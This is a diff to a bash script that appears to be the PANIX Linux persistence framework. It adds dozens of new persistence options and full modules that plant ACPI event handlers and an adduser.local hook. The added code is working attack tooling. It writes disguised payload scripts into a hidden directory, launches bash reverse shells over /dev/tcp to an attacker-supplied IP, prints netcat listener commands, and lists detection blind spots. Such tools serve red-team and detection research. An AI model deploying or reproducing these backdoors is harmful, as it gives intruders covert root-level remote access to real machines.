@@ -29,14 +29,26 @@ usage_user() {
 	echo "  --authorized-keys      Add public key to authorized keys"
 	echo "  --bind-shell           Execute backgrounded bind shell (supports multiple LOLBins)"
 	echo "  --cron                 Cron job persistence"
+	echo "  --dbus                 D-Bus session bus persistence (auto-executes on user login)"
 	echo "  --git                  Git persistence"
+	echo "  --gdb                  GDB .gdbinit persistence (developer-targeted, fires on gdb use)"
+	echo "  --less                 Less pager persistence (lessfilter)"
+	echo "  --mail                 Mail persistence (forward/procmailrc — no root needed)"
 	echo "  --malicious-container  Docker container with host escape (requires docker group permissions)"
+	echo "  --python-pth           Python .pth file persistence (pth/sitecustomize/usercustomize)"
 	echo "  --reverse-shell        Reverse shell persistence (supports multiple LOLBins)"
 	echo "  --shell-profile        Shell profile persistence"
+	echo "  --skel                 /etc/skel/ poisoning (forward-looking, new user persistence)"
 	echo "  --ssh-key              SSH key persistence"
+	echo "  --ssh-config           SSH client config persistence (fires on every outbound SSH)"
+	echo "  --sshrc                SSH session run commands persistence (root/user)"
 	echo "  --systemd              Systemd service persistence"
+	echo "  --systemd-dropin       Systemd .conf drop-in override persistence"
+	echo "  --tmux                 tmux/screen config persistence (fires on session start)"
+	echo "  --vim-plugin           Vim plugin persistence (fires on every vim/vi open)"
 	echo "  --web-shell            Web shell persistence (PHP/Python)"
 	echo "  --xdg                  XDG autostart persistence"
+	echo "  --graphical-session    Graphical session persistence (GDM/LightDM/SDDM/Xsession.d/Wayland)"
 	echo "  --revert               Revert most changes made by PANIX' default options"
 	echo "  --mitre-matrix         Display the MITRE ATT&CK Matrix for PANIX"
 	echo "  --quiet (-q)           Quiet mode (no banner)"
@@ -47,42 +59,92 @@ usage_root() {
 	echo "Root User Options:"
 	echo ""
 	echo "  --at                   At job persistence"
+	echo "  --acpi                 ACPI event handler persistence (hardware event trigger)"
+	echo "  --adduser-hook         adduser.local hook persistence (fires on user creation, Debian/Ubuntu)"
+	echo "  --audit                auditd plugin persistence (audit-event triggered execution)"
 	echo "  --authorized-keys      Add public key to authorized keys"
+	echo "  --alternatives         Alternatives (update-alternatives) persistence"
+	echo "  --auto-completion      Auto-completion hijack persistence (fires on tab-completion)"
+	echo "  --bash-completion      Bash completion hook persistence (fires on every new shell)"
+	echo "  --bash-env             BASH_ENV injection persistence (fires on non-interactive bash scripts)"
 	echo "  --backdoor-user        Create backdoor user"
 	echo "  --backdoor-system-user Create backdoor system user"
 	echo "  --bind-shell           Execute backgrounded bind shell (supports multiple LOLBins)"
+	echo "  --ca-cert              CA certificate update hook persistence (sleeper technique)"
 	echo "  --cap                  Add capabilities persistence"
+	echo "  --core-pattern         kernel.core_pattern pipe handler persistence (crash-triggered)"
 	echo "  --create-user          Create a new user"
 	echo "  --cron                 Cron job persistence"
-	echo "  --dbus                 D-Bus service persistence"
+	echo "  --cups                 CUPS backend/filter persistence (print job trigger)"
+	echo "  --dbus                 D-Bus persistence (system bus / session bus hijacking)"
+	echo "  --dhcp                 DHCP client hook persistence (dhclient/dhcpcd lease-event trigger)"
+	echo "  --dpkg-hooks           dpkg/APT post-invoke hook persistence (package operation trigger)"
+	echo "  --ebpf                eBPF magic packet backdoor (tc LOLBin, kernel-level trigger)"
+	echo "  --fail2ban             fail2ban action persistence (attack-triggered, self-sustaining)"
+	echo "  --fstab                fstab mount helper persistence (boot-time execution)"
 	echo "  --generator            Generator persistence"
 	echo "  --git                  Git hook/pager persistence"
+	echo "  --gdb                  GDB .gdbinit persistence (developer-targeted, fires on gdb use)"
 	echo "  --grub                 GRUB bootloader persistence"
+	echo "  --hwcaps               glibc-hwcaps shared library hijacking (no LD_PRELOAD, no config)"
+	echo "  --ifupdown             ifupdown if-up.d hook script persistence"
 	echo "  --initd                SysV Init (init.d) persistence"
+	echo "  --kernel-hook          Kernel install hook persistence (fires on kernel updates)"
+	echo "  --inputrc              Readline INPUTRC key binding persistence (keystroke-triggered)"
 	echo "  --initramfs            Initramfs persistence"
+	echo "  --inetd                inetd/xinetd super-server persistence (legacy, per-connection handler)"
+	echo "  --ld-audit             LD_AUDIT file-hiding rootkit (educational technique showcase)"
 	echo "  --ld-preload           LD_PRELOAD backdoor persistence"
+	echo "  --less                 Less pager persistence (lessfilter/lesspipe)"
 	echo "  --lkm                  Loadable Kernel Module (LKM) persistence"
+	echo "  --logrotate            Logrotate postrotate persistence"
+	echo "  --mail                 Mail persistence (alias/forward/content-filter/procmailrc)"
+	echo "  --modprobe             modprobe.d install hook persistence (kernel module load trigger)"
+	echo "  --modprobe-sysctl      kernel.modprobe sysctl hijack persistence (module auto-load trigger)"
 	echo "  --malicious-container  Docker container with host escape"
 	echo "  --malicious-package    Build and Install a package for persistence (DPKG/RPM)"
 	echo "  --motd                 Message Of The Day (MOTD) persistence (not available on RHEL derivatives)"
+	echo "  --needrestart          needrestart conf.d hook persistence (apt-operation triggered, Perl eval)"
 	echo "  --network-manager      NetworkManager dispatcher script persistence"
+	echo "  --nss                  NSS module persistence (dlopen'd into sudo, su, sshd, id, etc.)"
 	echo "  --package-manager      Package Manager persistence (APT/YUM/DNF)"
 	echo "  --pam                  Pluggable Authentication Module (PAM) persistence (backdoored PAM & pam_exec)"
 	echo "  --passwd-user          Add user to /etc/passwd directly"
 	echo "  --password-change      Change user password"
 	echo "  --polkit               Allow pkexec as any user through Polkit"
+	echo "  --python-pth           Python .pth file persistence (pth/sitecustomize/usercustomize)"
 	echo "  --rc-local             Run Control (rc.local) persistence"
 	echo "  --reverse-shell        Reverse shell persistence (supports multiple LOLBins)"
+	echo "  --rsyslog              rsyslog omprog persistence (log-event triggered execution)"
 	echo "  --rootkit              Diamorphine (LKM) rootkit persistence"
+	echo "  --shadow-suid          Shadow SUID persistence (binfmt_misc, invisible to find -perm)"
+	echo "  --share                Share/mount persistence (fstab/nfs/samba)"
 	echo "  --shell-profile        Shell profile persistence"
+	echo "  --skel                 /etc/skel/ poisoning (forward-looking, new user persistence)"
+	echo "  --snmp                 SNMP extend persistence (remote network trigger, zero process)"
 	echo "  --ssh-key              SSH key persistence"
+	echo "  --ssh-config           SSH client config persistence (Match exec, lateral-movement trigger)"
+	echo "  --sshd-opts            SSHD AuthorizedKeysCommand proxy persistence"
+	echo "  --sshrc                SSH session run commands persistence (root/user)"
+	echo "  --sudo-plugin          Sudo audit plugin persistence"
 	echo "  --sudoers              Sudoers persistence"
 	echo "  --suid                 SUID persistence"
 	echo "  --system-binary        System binary persistence"
+	echo "  --system-sleep         systemd system-sleep hook persistence (suspend/resume trigger)"
 	echo "  --systemd              Systemd service persistence"
+	echo "  --systemd-dropin       Systemd .conf drop-in override persistence"
+	echo "  --systemd-path         systemd .path unit persistence (filesystem-event trigger)"
+	echo "  --systemd-shutdown     systemd system-shutdown hook persistence (shutdown/reboot trigger)"
+	echo "  --systemd-socket       systemd socket activation persistence (zero-process bind shell)"
+	echo "  --tcp-wrappers         TCP wrappers spawn persistence (/etc/hosts.allow connection trigger)"
+	echo "  --tmux                 tmux/screen config persistence (fires on session start)"
+	echo "  --tmpfiles             Tmpfiles.d persistence enabler (self-healing profile.d payload)"
 	echo "  --udev                 Udev (driver) persistence"
+	echo "  --user-env-generator   systemd user-environment-generator persistence (user session trigger)"
+	echo "  --vim-plugin           Vim plugin persistence (fires on every vim/vi open)"
 	echo "  --web-shell            Web shell persistence (PHP/Python)"
 	echo "  --xdg                  XDG autostart persistence"
+	echo "  --graphical-session    Graphical session persistence (GDM/LightDM/SDDM/Xsession.d/Wayland)"
 	echo "  --revert               Revert most changes made by PANIX' default options"
 	echo "  --mitre-matrix         Display the MITRE ATT&CK Matrix for PANIX"
 	echo "  --quiet (-q)           Quiet mode (no banner)"
@@ -94,42 +156,93 @@ revert_all() {
 	echo "[+] Reverting all modules..."
 	
 	local modules=(
+		revert_alternatives
+		revert_auto_completion
+		revert_bash_completion
+		revert_bash_env
 		revert_at
+		revert_acpi
+		revert_audit
 		revert_authorized_keys
+		revert_adduser_hook
 		revert_backdoor_user
+		revert_backdoor_system_user
 		revert_bind_shell
+		revert_ca_cert
 		revert_cap
+		revert_core_pattern
 		revert_create_user
 		revert_cron
+		revert_cups
 		revert_dbus
+		revert_dhcp
+		revert_dpkg_hooks
+		revert_ebpf
+		revert_fail2ban
+		revert_fstab
 		revert_generator
+		revert_gdb
 		revert_git
 		revert_grub
+		revert_hwcaps
+		revert_ifupdown
+		revert_inetd
 		revert_initd
+		revert_inputrc
 		revert_initramfs
+		revert_kernel_hook
+		revert_ld_audit
 		revert_ld_preload
+		revert_less
 		revert_lkm
+		revert_logrotate
 		revert_malicious_container
 		revert_malicious_package
-		revert_motd_backdoor
+		revert_mail
+		revert_modprobe
+		revert_modprobe_sysctl
+		revert_motd
+		revert_needrestart
 		revert_network_manager
+		revert_nss
 		revert_package_manager
 		revert_pam
 		revert_passwd_user
 		revert_password_change
 		revert_polkit
+		revert_python_pth
 		revert_rc_local
 		revert_reverse_shell
 		revert_rootkit
+		revert_rsyslog
+		revert_shadow_suid
+		revert_share
 		revert_shell_profile
+		revert_skel
+		revert_snmp
 		revert_ssh_key
+		revert_ssh_config
+		revert_sshd_opts
+		revert_sshrc
+		revert_sudo_plugin
 		revert_sudoers
 		revert_suid
 		revert_system_binary
+		revert_system_sleep
 		revert_systemd
+		revert_systemd_dropin
+		revert_systemd_path
+		revert_systemd_shutdown
+		revert_systemd_socket
+		revert_tcp_wrappers
+		revert_tmux
+		revert_tmpfiles
 		revert_udev
+		revert_user_env_generator
+		revert_vim_plugin
 		revert_web_shell
 		revert_xdg
+		revert_graphical_session
 	)
 
 	# Disable exit on error
@@ -166,6 +279,1075 @@ revert_all() {
 	echo "[+] Reversion of all modules complete."
 }
 
+
+# Module: setup_acpi.sh
+setup_acpi() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# ACPI event handler persistence.
+	#
+	# Abuses acpid's event handling mechanism to execute a payload when
+	# hardware or input events occur (power, lid, volume, key events, etc.).
+	#
+	# Drops an event definition in /etc/acpi/events/ and a handler script
+	# in /etc/acpi/. acpid executes the handler when the event fires.
+	#
+	# Installs both a specific power-button rule and a catch-all rule.
+	# The catch-all can fire on frequent, non-destructive events such as
+	# button/volumeup or button/up when the host reports them through acpid.
+	#
+	# Root only: requires write access to /etc/acpi/
+	# Requires: acpid installed and running
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_acpi() {
+		echo "Usage: ./panix.sh --acpi [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --acpi --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --acpi --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_acpi
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --acpi: $1"
+				echo "Try './panix.sh --acpi --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --acpi requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --acpi --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if acpid is available
+	if ! command -v acpid &>/dev/null && ! [[ -d /etc/acpi/events ]]; then
+		echo "[-] acpid is not installed."
+		echo "[*] Install it with: sudo apt install acpid   (Debian/Ubuntu)"
+		echo "                     sudo yum install acpid   (RHEL/CentOS)"
+		exit 1
+	fi
+
+	# Check if acpid is running
+	if ! systemctl is-active acpid &>/dev/null 2>&1; then
+		echo "[!] Warning: acpid is not currently running."
+		echo "[*] Start it with: sudo systemctl start acpid && sudo systemctl enable acpid"
+		echo "[*] Proceeding with installation (will activate when acpid starts)."
+	fi
+
+	# Create directories
+	mkdir -p /etc/acpi/events
+	mkdir -p /etc/acpi
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.acpi-payload"
+	mkdir -p "$panix_dir"
+
+	# Create payload script
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# ACPI power management helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_ac_lf="/tmp/.acpi-handler.lock"
+_ac_cd=30
+if [ -f "\$_ac_lf" ]; then
+    _ac_lt=\$(stat -c %Y "\$_ac_lf" 2>/dev/null || echo 0)
+    _ac_now=\$(date +%s)
+    if [ \$((_ac_now - _ac_lt)) -lt \$_ac_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_ac_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# ACPI power management helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_ac_lf="/tmp/.acpi-handler.lock"
+_ac_cd=30
+if [ -f "\$_ac_lf" ]; then
+    _ac_lt=\$(stat -c %Y "\$_ac_lf" 2>/dev/null || echo 0)
+    _ac_now=\$(date +%s)
+    if [ \$((_ac_now - _ac_lt)) -lt \$_ac_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_ac_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Create ACPI handler script
+	local handler_script="/etc/acpi/panix-handler.sh"
+	cat > "$handler_script" << 'HANDLER_EOF'
+#!/bin/bash
+# PANIX ACPI event handler
+HANDLER_EOF
+
+	cat >> "$handler_script" << HANDLER_EOF
+${payload_script} &
+HANDLER_EOF
+
+	chmod 0755 "$handler_script"
+	echo "[+] Created handler script: $handler_script"
+
+	# Create event definition
+	# We use multiple events for broader trigger coverage
+	local event_file="/etc/acpi/events/panix-power"
+	cat > "$event_file" << EOF
+# PANIX ACPI power event handler
+event=button[ /]power
+action=${handler_script} %e
+EOF
+	echo "[+] Created event definition: $event_file"
+
+	# Also create a catch-all event for maximum coverage (optional)
+	local event_file_any="/etc/acpi/events/panix-any"
+	cat > "$event_file_any" << EOF
+# PANIX ACPI catch-all event handler
+event=.*
+action=${handler_script} %e
+EOF
+	echo "[+] Created catch-all event definition: $event_file_any"
+
+	# Restart acpid to pick up new events
+	if systemctl is-active acpid &>/dev/null 2>&1; then
+		systemctl restart acpid 2>/dev/null
+		echo "[+] Restarted acpid"
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] ACPI event handler persistence established!"
+	echo "[*] Event definitions: $event_file, $event_file_any"
+	echo "[*] Handler script: $handler_script"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Any event reported by acpid (power, lid, volume, key events, etc.)."
+	echo "[*] The catch-all rule (event=.*) invokes the handler for every reported event."
+	echo "[*] Discover a harmless trigger first: sudo acpi_listen"
+	echo "[*] Example: button/up may fire when Up Arrow is used to browse shell history."
+	echo "[*] The power-button rule is also installed, but shutdown can interrupt long-running payloads."
+	echo "[*] Payload throttle: best effort, once per 30 seconds."
+	echo "[*] Survives reboots: yes, when acpid remains installed and enabled."
+	echo "[*] The handler can also stage another durable mechanism, such as cron or systemd."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - /etc/acpi/events/ is almost never audited"
+	echo "    - ACPI handlers are legitimate system components"
+	echo "    - No process visible until triggered"
+}
+
+# Revert Module: revert_acpi.sh
+revert_acpi() {
+	# Revert ACPI event handler persistence.
+	#
+	# Removes PANIX-deployed event definitions from /etc/acpi/events/,
+	# handler scripts from /etc/acpi/, and payload scripts. Restarts
+	# acpid to apply changes.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove event definitions
+	for evt in /etc/acpi/events/panix-power /etc/acpi/events/panix-any; do
+		if [[ -f "$evt" ]]; then
+			rm -f "$evt"
+			echo "[+] Removed event definition: $evt"
+			found=1
+		fi
+	done
+
+	# Remove handler script
+	local handler="/etc/acpi/panix-handler.sh"
+	if [[ -f "$handler" ]]; then
+		rm -f "$handler"
+		echo "[+] Removed handler: $handler"
+		found=1
+	fi
+
+	# Remove payload script
+	local payload="/usr/local/lib/.panix/.acpi-payload"
+	if [[ -f "$payload" ]]; then
+		rm -f "$payload"
+		echo "[+] Removed: $payload"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.acpi-handler.lock 2>/dev/null
+
+	# Restart acpid
+	if [[ $found -gt 0 ]] && systemctl is-active acpid &>/dev/null 2>&1; then
+		systemctl restart acpid 2>/dev/null
+		echo "[+] Restarted acpid"
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX ACPI persistence artifacts found."
+	else
+		echo "[+] ACPI persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_adduser_hook.sh
+setup_adduser_hook() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# adduser.local user creation hook persistence.
+	#
+	# /usr/local/sbin/adduser.local is called by adduser(8) after
+	# successfully creating a new user account. This is a forward-looking
+	# persistence technique: the payload fires when an admin creates
+	# a new user - a high-value operational event.
+	#
+	# The script receives: $1=username $2=uid $3=gid $4=home_directory
+	#
+	# This is different from --skel:
+	#   --skel:          seeds FILES into new user home directories
+	#   --adduser-hook:  EXECUTES CODE when a user is created
+	#   --skel is passive (waits for user to open a shell)
+	#   --adduser-hook is immediate (fires during adduser execution)
+	#
+	# The payload runs with ROOT privileges (adduser runs as root).
+	#
+	# Root only: /usr/local/sbin/ is owned by root.
+	#
+	# Primarily Debian/Ubuntu (adduser package). RHEL/Fedora use
+	# useradd(8) which does not support .local hooks.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_adduser_hook() {
+		echo "Usage: ./panix.sh --adduser-hook [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --adduser-hook --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --adduser-hook --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Test trigger:"
+				echo "  sudo adduser --disabled-password --gecos '' testuser123"
+				echo "  sudo userdel -r testuser123  # clean up"
+				exit 0
+				;;
+			--help|-h )
+				usage_adduser_hook
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --adduser-hook: $1"
+				echo "Try './panix.sh --adduser-hook --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		echo "    /usr/local/sbin/ is owned by root."
+		exit 1
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --adduser-hook --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --adduser-hook --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --adduser-hook --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --adduser-hook --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Check for adduser
+	# ================================================================
+	#
+	# On Debian/Ubuntu, adduser(8) is a Perl script that calls
+	# /usr/local/sbin/adduser.local after creating a user.
+	# On RHEL/Fedora, adduser is a symlink to useradd(8) which
+	# does NOT support .local hooks.
+
+	if ! command -v adduser &>/dev/null; then
+		echo "[-] Error: adduser not found."
+		echo "    This technique requires the Debian/Ubuntu adduser package."
+		echo ""
+		echo "[*] To install:"
+		echo "    Debian/Ubuntu: sudo apt install adduser"
+		exit 1
+	fi
+
+	# Check if adduser is the Perl version (Debian) or a useradd symlink (RHEL)
+	local adduser_path
+	adduser_path=$(command -v adduser)
+	if file "$adduser_path" 2>/dev/null | grep -qiE 'ELF|executable'; then
+		echo "[!] Warning: adduser appears to be a binary (likely useradd symlink)."
+		echo "    On RHEL/Fedora, adduser is a symlink to useradd which does"
+		echo "    NOT call /usr/local/sbin/adduser.local."
+		echo "    This hook will NOT fire on this system."
+		echo ""
+		echo "    Consider using --skel instead for forward-looking persistence."
+		echo ""
+		echo "[*] Continuing anyway (hook file will be created for reference)..."
+	else
+		echo "[*] Detected Debian/Ubuntu-style adduser (Perl script)."
+	fi
+
+	# ================================================================
+	# Step 1: Create payload script
+	# ================================================================
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.adduser-payload"
+
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# User account initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# User account initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 2: Create or inject into adduser.local
+	# ================================================================
+	#
+	# /usr/local/sbin/adduser.local is called by adduser(8) with:
+	#   $1 = username
+	#   $2 = uid
+	#   $3 = gid
+	#   $4 = home directory
+	#
+	# The file must be executable (-x check in adduser source).
+	#
+	# If the file already exists, we append our block (preserving
+	# existing functionality). PANIX markers enable clean revert.
+
+	local hook_script="/usr/local/sbin/adduser.local"
+
+	# Ensure /usr/local/sbin/ exists
+	mkdir -p /usr/local/sbin
+
+	local hook_block
+	read -r -d '' hook_block << 'HOOK_BLOCK' || true
+
+# Account provisioning subsystem # PANIX_ADDUSER_START
+_ah_lf="/tmp/.adduser-hook.lock"
+_ah_cd=30
+_ah_run=1
+if [ -f "$_ah_lf" ]; then
+    _ah_lt=$(stat -c %Y "$_ah_lf" 2>/dev/null || echo 0)
+    _ah_now=$(date +%s)
+    if [ $((_ah_now - _ah_lt)) -lt $_ah_cd ] 2>/dev/null; then
+        _ah_run=0
+    fi
+fi
+if [ "$_ah_run" -eq 1 ]; then
+    touch "$_ah_lf" 2>/dev/null
+    nohup setsid /usr/local/lib/.panix/.adduser-payload </dev/null >/dev/null 2>&1 & # PANIX
+fi
+unset _ah_lf _ah_cd _ah_lt _ah_now _ah_run
+# PANIX_ADDUSER_END
+HOOK_BLOCK
+
+	if [[ -f "$hook_script" ]]; then
+		# File already exists - check if already injected
+		if grep -q "PANIX_ADDUSER_START" "$hook_script" 2>/dev/null; then
+			echo "[!] Already injected into $hook_script - skipping."
+		else
+			cp -p "$hook_script" "${hook_script}.panix.bak"
+			echo "[*] Backed up existing $hook_script"
+			echo "$hook_block" >> "$hook_script"
+			echo "[+] Appended hook block to: $hook_script"
+		fi
+	else
+		# Create new hook script
+		cat > "$hook_script" << 'SHEBANG_EOF'
+#!/bin/bash
+# User account post-creation hook
+# Called by adduser(8) after creating a new user.
+# Arguments: $1=username $2=uid $3=gid $4=home_directory
+SHEBANG_EOF
+		echo "$hook_block" >> "$hook_script"
+		echo "" >> "$hook_script"
+		echo "exit 0" >> "$hook_script"
+		echo "[+] Created hook script: $hook_script"
+	fi
+
+	# Must be executable for adduser to call it
+	chmod 0755 "$hook_script"
+
+	# ================================================================
+	# Step 3: Show current hook content
+	# ================================================================
+
+	echo ""
+	echo "[*] Hook script content:"
+	while IFS= read -r line; do
+		echo "      $line"
+	done < "$hook_script"
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] adduser.local hook persistence established!"
+	echo "[*] Hook: $hook_script"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: every time 'adduser <username>' is run."
+	echo "    The payload fires AFTER the user is created successfully."
+	echo "    Runs with ROOT privileges (adduser requires root)."
+	echo ""
+	echo "[*] This is FORWARD-LOOKING persistence:"
+	echo "    - Sits dormant until an admin creates a new user"
+	echo "    - User creation is a high-value operational event"
+	echo "    - Ideal as a supplementary technique alongside always-on methods"
+	echo ""
+	echo "[*] Different from --skel:"
+	echo "    --skel:          seeds files (runs when new user opens shell)"
+	echo "    --adduser-hook:  executes code (runs immediately during adduser)"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (hook script persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check cron, systemd, shell profiles"
+	echo "    - /usr/local/sbin/adduser.local is almost never audited"
+	echo "    - It's a legitimate hook point documented in adduser(8)"
+	echo ""
+	echo "[*] Compatibility:"
+	echo "    - Debian/Ubuntu: fully supported (adduser is a Perl script)"
+	echo "    - RHEL/Fedora: NOT supported (adduser is a useradd symlink)"
+	echo ""
+	echo "[*] To test:"
+	echo "    sudo adduser --disabled-password --gecos '' testuser123"
+	echo "    sudo userdel -r testuser123  # clean up after testing"
+}
+
+# Revert Module: revert_adduser_hook.sh
+revert_adduser_hook() {
+	usage_revert_adduser_hook() {
+		echo "Usage: ./panix.sh --revert adduser-hook"
+		echo "Reverts any changes made by the setup_adduser_hook module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove PANIX block from adduser.local
+	# ================================================================
+
+	local hook_script="/usr/local/sbin/adduser.local"
+
+	if [[ -f "$hook_script" ]] && grep -q "PANIX_ADDUSER_START" "$hook_script" 2>/dev/null; then
+		if [[ -f "${hook_script}.panix.bak" ]]; then
+			mv "${hook_script}.panix.bak" "$hook_script"
+			echo "[+] Restored $hook_script from backup"
+		else
+			# Remove the injected block between markers
+			sed -i '/# PANIX_ADDUSER_START/,/# PANIX_ADDUSER_END/d' "$hook_script"
+			# Also remove the "Account provisioning" comment line before the block
+			sed -i '/# Account provisioning subsystem/d' "$hook_script"
+
+			# If file is now effectively empty (just shebang + exit 0), remove it
+			local non_empty_lines
+			non_empty_lines=$(grep -cvE '^\s*$|^\s*#|^exit' "$hook_script" 2>/dev/null) || non_empty_lines=0
+			if [[ $non_empty_lines -eq 0 ]]; then
+				rm -f "$hook_script"
+				echo "[+] Removed empty $hook_script"
+			else
+				echo "[+] Removed PANIX block from $hook_script"
+			fi
+		fi
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.adduser-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.adduser-hook.lock" ]]; then
+		rm -f "/tmp/.adduser-hook.lock"
